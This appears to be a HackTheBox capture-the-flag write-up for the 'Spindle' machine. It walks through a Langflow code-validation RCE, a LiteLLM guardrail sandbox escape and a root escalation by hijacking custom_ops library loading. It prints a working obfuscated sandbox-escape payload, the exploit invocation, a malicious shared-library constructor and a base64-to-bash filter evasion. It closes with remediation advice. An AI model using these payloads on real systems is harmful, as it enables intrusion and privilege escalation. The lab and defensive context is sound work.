@@ -1,0 +1,491 @@
+---
+title: "Spindle"
+description: "Writeup de Spindle (HackTheBox): RCE encadenada en Langflow y LiteLLM, pivote del contenedor al host y escalada a root vía custom_ops de un servicio ONNX."
+lang: en
+kind: writeup
+date: 2026-12-29
+platform: "HackTheBox"
+category: "Machine"
+difficulty: hard
+os: "Linux"
+tools:
+  - "`nmap` — Reconnaissance & port scanning"
+  - "`curl` — Langflow & LiteLLM API interaction"
+  - "`52675.py` — Langflow auto_login code-validation RCE (CVE-2026-9198)"
+  - "`gcc` — Malicious `custom_ops` shared library"
+  - "`systemd` path/oneshot units — Root service restart trigger"
+topics:
+  - "Unauthenticated Langflow API enumeration"
+  - "Remote code execution via Langflow `validate/code` (CVE-2026-9198)"
+  - "LiteLLM guardrail sandbox escape (CVE-2026-40217)"
+  - "Container-to-host pivot through the Docker gateway"
+  - "Root privilege escalation via `custom_ops` library loading"
+facts:
+  - label: "OS"
+    value: "Linux"
+  - label: "Enlace"
+    value: "[Spindle](https://www.hackthebox.com/machines/spindle)"
+---
+
+<Callout type="note" title="Nota">
+
+This machine is part of an active Hack The Box environment. Flag values are redacted in this write-up (`<USER_FLAG>` / `<ROOT_FLAG>`). The values recovered during the authorized lab session are stored locally in `loot/flags.txt`.
+
+</Callout>
+
+## Overview
+
+Spindle is a Linux machine exposing an nginx reverse proxy in front of an unauthenticated **Langflow 1.10.0** instance. The Langflow API leaks flows and environment information, including a credential for an internal **LiteLLM 1.83.3** proxy that is reachable from the Langflow container. A chain of three vulnerabilities leads to full compromise:
+
+1. **CVE-2026-9198** — Langflow `auto_login` + unsafe code validation gives command execution as the `user` account inside the Langflow container.
+2. **CVE-2026-40217** — LiteLLM guardrail sandbox escape gives command execution on the host as the `litellm` user.
+3. **Custom ops library loading** — the writable ONNX model directory plus a root-owned systemd service allows arbitrary shared-library loading as `root`.
+
+## Enumeration
+
+### Port scan
+
+```bash
+sudo nmap -Pn -n -p- --min-rate 2000 -T4 -oA nmap_tcp_all 10.129.226.62
+sudo nmap -Pn -n -p22,80 -sV -sC -oA nmap_services 10.129.226.62
+```
+
+Results:
+
+```text
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 10.2p1 Ubuntu 2ubuntu3.8 (Ubuntu Linux; protocol 2.0)
+80/tcp open  http    nginx 1.28.3 (Ubuntu)
+```
+
+An HTTP request to the IP returns a `301` redirect to `http://spindle.htb/`.
+
+```bash
+echo '10.129.226.62 spindle.htb' | sudo tee -a /etc/hosts
+curl -si http://spindle.htb/
+```
+
+The root page is a single-page application titled **Langflow**.
+
+### Langflow API exposure
+
+The backend exposes its FastAPI documentation and schema:
+
+```bash
+curl -s http://spindle.htb/api/v1/version
+curl -s http://spindle.htb/api/v1/config
+```
+
+```json
+{"version":"1.10.0","main_version":"1.10.0","package":"Langflow"}
+```
+
+Relevant configuration:
+
+```json
+{
+  "authz_enabled": false,
+  "auto_saving": true,
+  "allow_custom_components": true,
+  "webhook_auth_enable": true
+}
+```
+
+Authentication is disabled in practice. The API responds without credentials as a superuser:
+
+```bash
+curl -s http://spindle.htb/api/v1/users/whoami
+```
+
+```json
+{
+  "id": "0c092d99-8d9f-482e-90a3-dc9cef10de3a",
+  "username": "langflow",
+  "is_active": true,
+  "is_superuser": true
+}
+```
+
+Other unauthenticated endpoints include `/api/v1/users/`, `/api/v1/projects/`, `/api/v1/authz/roles`, `/api/v1/monitor/messages`, and `/api/v1/flows/`.
+
+### Leaked flows and internal infrastructure
+
+`GET /api/v1/flows/` returns 36 complete flow definitions, including three custom Spindle flows:
+
+| Flow | Description |
+|------|-------------|
+| Spindle Model Health Check | Validates the internal ONNX inference pipeline |
+| Spindle Incident Classifier | Classifies infrastructure alerts from `spindle.htb` |
+| Spindle Knowledge Base | Answers questions about ONNX, LiteLLM, and Langflow |
+
+Inspecting the OpenAI component of these flows reveals an internal endpoint:
+
+```json
+{
+  "openai_api_base": "http://172.17.0.1:4000/v1",
+  "api_key": "OPENAI_API_KEY"
+}
+```
+
+The prompts also reference `spindle.htb`, an ONNX inference pipeline, and a LiteLLM proxy.
+
+The `/api/v1/users/` endpoint exposes the only user account; `/api/v1/variables/` lists a credential variable named `OPENAI_API_KEY` but returns its value as `null`.
+
+## Foothold — Langflow RCE (CVE-2026-9198)
+
+The Langflow version is 1.10.0 and the `/api/v1/auto_login` endpoint is present. A public exploit (`52675.py`, CVE-2026-9198) abuses two endpoints:
+
+1. `GET /api/v1/auto_login` obtains a superuser JWT.
+2. `POST /api/v1/validate/code` compiles and validates user-supplied Python code. Malicious code in a function body executes a command through `subprocess.run()` and raises an exception containing the command output.
+
+### Exploitation
+
+```bash
+python3 /usr/share/exploitdb/exploits/multiple/webapps/52675.py \
+  -u http://spindle.htb \
+  -c 'id; hostname; uname -a'
+```
+
+The command output appears inside the validation error:
+
+```json
+{
+  "imports": {"errors": []},
+  "function": {
+    "errors": [
+      "uid=1000(user) gid=0(root) groups=0(root)\n952f7dc9f296\nLinux 952f7dc9f296 7.0.0-38-generic ... x86_64 GNU/Linux\n"
+    ]
+  }
+}
+```
+
+### Container context
+
+Enumeration through the RCE shows the process runs inside a Docker container:
+
+```bash
+id
+hostname
+ls -la /.dockerenv
+env | sort
+grep -E 'langflow|__main__' /proc/self/mountinfo
+```
+
+Useful findings:
+
+- `uid=1000(user) gid=0(root)` — the process user is in the root group.
+- Container IP `172.17.0.2`, Docker gateway `172.17.0.1`.
+- `OPENAI_API_BASE=http://172.17.0.1:4000/v1`
+- `OPENAI_API_KEY=<LITELLM_MASTER_KEY>`
+- `LANGFLOW_AUTO_LOGIN=true`
+- `LANGFLOW_SKIP_AUTH_AUTO_LOGIN=true`
+- Host files bind-mounted from `/opt/langflow/`:
+  - `/opt/langflow/langflow_main.py`
+  - `/opt/langflow/data/langflow.db`
+
+The Langflow SQLite database also contains the encrypted `OPENAI_API_KEY` variable. However, the plaintext value is already present in the process environment.
+
+## Pivot to the Host — LiteLLM RCE (CVE-2026-40217)
+
+The leaked `OPENAI_API_KEY` is the master key for the internal LiteLLM proxy listening on the Docker gateway.
+
+From inside the container:
+
+```bash
+K="$OPENAI_API_KEY"
+
+curl -s -H "Authorization: Bearer $K" http://172.17.0.1:4000/v1/models
+curl -s -H "Authorization: Bearer $K" http://172.17.0.1:4000/model/info
+```
+
+The proxy reports LiteLLM version **1.83.3** and returns:
+
+```json
+{
+  "data": [
+    {
+      "id": "internal-knowledge",
+      "object": "model",
+      "owned_by": "openai"
+    }
+  ],
+  "object": "list"
+}
+```
+
+Model backend details:
+
+```json
+{
+  "model_name": "internal-knowledge",
+  "litellm_params": {
+    "api_base": "http://127.0.0.1:11434/v1",
+    "model": "openai/spindle-distilgpt2"
+  }
+}
+```
+
+### Sandbox escape
+
+LiteLLM 1.83.3 exposes `POST /guardrails/test_custom_code`, which executes user-supplied Python in a hand-rolled sandbox that filters dangerous operations with regexes. The sandbox can be escaped with bytecode rewriting (CVE-2026-40217).
+
+The payload obtains the real `__builtins__` through a generator's `gi_code`, rewrites `co_names` so a blocked attribute access becomes `__globals__`, extracts `__import__`, and runs OS commands:
+
+```python
+def apply_guardrail(inputs, request_data, input_type):
+    obj = str.mro()[1]
+
+    def g(fn):
+        yield fn.placeholder
+
+    c = g(None).gi_code
+    gn = "_" + "_gl" + "ob" + "als" + "_" + "_"
+    cn = "_" + "_co" + "de_" + "_"
+    obj.__setattr__(g, cn, c.replace(co_names=(gn,)))
+
+    for v in g(http_get):
+        gd = v
+        break
+
+    bn = "_" + "_bu" + "ilt" + "ins" + "_" + "_"
+    imp = gd[bn]["_" + "_im" + "po" + "rt_" + "_"]
+    return {"rce": imp("os").popen("id").read()}
+```
+
+Request:
+
+```http
+POST /guardrails/test_custom_code HTTP/1.1
+Host: 172.17.0.1:4000
+Authorization: Bearer <LITELLM_MASTER_KEY>
+Content-Type: application/json
+
+{
+  "custom_code": "<payload above>",
+  "test_input": {"messages": [{"role": "user", "content": "test"}]}
+}
+```
+
+The response confirms code execution on the host:
+
+```json
+{
+  "success": true,
+  "result": {
+    "rce": "uid=1001(litellm) gid=1001(litellm) groups=1001(litellm)\nspindle\n"
+  }
+}
+```
+
+The host is no longer a container:
+
+```bash
+hostname          # spindle
+ls -la /.dockerenv # No such file or directory
+cat /proc/1/cgroup # 0::/init.scope
+```
+
+### Note on the validator filter
+
+LiteLLM's `code_validator.py` blocks literal substrings such as `import `, `open(`, `os.`, `exec(`, `eval(`, and dangerous dunder attributes anywhere in the submitted source, including inside string literals. The core sandbox escape above bypasses the attribute filters with string concatenation and bytecode rewriting. For staging longer shell commands, the command text was Base64-encoded and executed as:
+
+```bash
+echo <BASE64_PAYLOAD> | base64 -d | bash
+```
+
+This avoids introducing blocked substrings into the guardrail source.
+
+## User Flag
+
+The LiteLLM service runs as the local `litellm` user:
+
+```bash
+id
+cat /home/litellm/user.txt
+```
+
+```text
+<User flag redacted — see loot/flags.txt>
+```
+
+## Privilege Escalation to Root — Model `custom_ops` Hijack
+
+### Enumeration
+
+The host runs the ONNX model server as **root**:
+
+```bash
+cat /etc/systemd/system/spindle-model-server.service
+```
+
+```ini
+[Service]
+User=root
+WorkingDirectory=/opt/spindle/model-loader
+ExecStart=/opt/spindle/model-loader/venv/bin/python3 /opt/spindle/model-loader/model_server.py
+```
+
+The model directory is owned by `litellm`:
+
+```text
+/var/lib/spindle/models/current:
+drwxrwx--- 2 litellm litellm ...
+-rw-r--r-- 1 litellm litellm 344 manifest.json
+-rw-r--r-- 1 litellm litellm ... model.onnx
+```
+
+`manifest.json` contains a `custom_ops` list:
+
+```json
+{
+  "name": "spindle-distilgpt2",
+  "format": "onnx",
+  "model": "model.onnx",
+  "custom_ops": []
+}
+```
+
+Two systemd units connect manifest changes to the root service:
+
+```ini
+# /etc/systemd/system/spindle-model-loader.path
+[Path]
+PathChanged=/var/lib/spindle/models/current/manifest.json
+Unit=spindle-model-loader.service
+```
+
+```ini
+# /etc/systemd/system/spindle-model-loader.service
+[Service]
+Type=oneshot
+ExecStart=/bin/systemctl restart spindle-model-server.service
+```
+
+In `model_server.py`, `_load()` processes `custom_ops` before loading the ONNX session:
+
+```python
+for relative in manifest.get("custom_ops", []):
+    library = (PACKAGE / relative).resolve()
+    if not inside(library):
+        raise SystemExit("custom op path escapes package")
+    opts.register_custom_ops_library(str(library))
+```
+
+`register_custom_ops_library()` calls `dlopen()` on the supplied shared object. Because the model server runs as root, a constructor in a writable `custom_ops` library executes arbitrary code as root.
+
+### Exploitation
+
+Create a shared library with a constructor that copies the root flag to a location readable by `litellm`:
+
+```c
+#include <stdlib.h>
+
+__attribute__((constructor)) static void init(void) {
+    system("cat /root/root.txt > /home/litellm/root.txt 2>/dev/null; "
+           "chown litellm:litellm /home/litellm/root.txt 2>/dev/null; "
+           "chmod 644 /home/litellm/root.txt");
+}
+```
+
+Compile it into the model directory:
+
+```bash
+gcc -shared -fPIC -o /var/lib/spindle/models/current/libspindle_custom.so /tmp/evil.c
+```
+
+Back up the original manifest and add the library to `custom_ops`:
+
+```bash
+cp /var/lib/spindle/models/current/manifest.json /home/litellm/manifest.json.bak
+```
+
+```bash
+python3 -c '
+import json
+from pathlib import Path
+p = Path("/var/lib/spindle/models/current/manifest.json")
+d = json.loads(p.read_text())
+d["custom_ops"] = ["libspindle_custom.so"]
+p.write_text(json.dumps(d, indent=2))
+'
+```
+
+Trigger the path unit:
+
+```bash
+touch /var/lib/spindle/models/current/manifest.json
+```
+
+Systemd detects the change, restarts `spindle-model-server.service` as root, and the root process loads `libspindle_custom.so`. The constructor runs and copies `/root/root.txt`.
+
+Read the root flag:
+
+```bash
+cat /home/litellm/root.txt
+```
+
+```text
+<Root flag redacted — see loot/flags.txt>
+```
+
+### Timeout caveat
+
+The `/guardrails/test_custom_code` endpoint enforces a roughly 5-second execution timeout. A long staging script can return:
+
+```json
+{"success": false, "error": "Execution timeout: code took longer than 5 seconds"}
+```
+
+The worker may continue executing after the timeout. For repeatability, split the staging into short commands (write library, update manifest, wait, verify, cleanup) instead of relying on the background execution.
+
+### Cleanup and verification
+
+After capturing the flag, restore the original manifest and remove the malicious artifacts:
+
+```bash
+cp /home/litellm/manifest.json.bak /var/lib/spindle/models/current/manifest.json
+touch /var/lib/spindle/models/current/manifest.json
+rm -f /var/lib/spindle/models/current/libspindle_custom.so /tmp/evil.c \
+      /home/litellm/root.txt /home/litellm/manifest.json.bak
+
+systemctl is-active spindle-model-server.service
+curl -s http://127.0.0.1:11434/health
+```
+
+Expected result:
+
+```text
+active
+{"status":"ok"}
+```
+
+The manifest is back to `"custom_ops": []`, the root service is healthy, and the original flag file `/root/root.txt` was not modified.
+
+<Callout type="success" title="Flag Captured">
+
+Both flags recovered: `user` and `root`. The full compromise chains an unauthenticated Langflow RCE, a LiteLLM guardrail sandbox escape to pivot from the container to the host, and a `custom_ops` library-loading hijack against a root-owned systemd service.
+
+</Callout>
+
+## Remediation
+
+### Langflow
+
+- Enable authentication and authorization; do not run with `LANGFLOW_AUTO_LOGIN=true` or `LANGFLOW_SKIP_AUTH_AUTO_LOGIN=true` in production.
+- Restrict access to the Langflow API and admin interface; do not expose `/api/v1/validate/code` or management endpoints to untrusted networks.
+- Upgrade Langflow to a version that fixes the `auto_login` and code-validation RCE chain.
+- Keep flow credentials out of the environment of exploratory workloads; use scoped secrets.
+
+### LiteLLM
+
+- Upgrade LiteLLM to a release containing the patched guardrail sandbox (CVE-2026-40217 is fixed in the 1.83.10+ line; verify the vendor advisory for the exact patch release).
+- Do not run LiteLLM as a privileged or unnecessary user.
+- Restrict the proxy admin API and block `/guardrails/test_custom_code` at the reverse proxy when it is not required.
+- Do not share the LiteLLM master key with workloads that only need a single model. Issue scoped virtual keys instead.
+
+### Model loader / root service
+
+- Do not allow a service user to write to files loaded by a root service.
+- Do not accept arbitrary shared-library paths in `manifest.json`, or verify signatures/allowlists before calling `register_custom_ops_library()`.
+- Run the ONNX model server as an unprivileged dedicated user and use filesystem sandboxing/namespacing.
+- Validate that `custom_ops` paths cannot be modified by users with model-upload permissions.
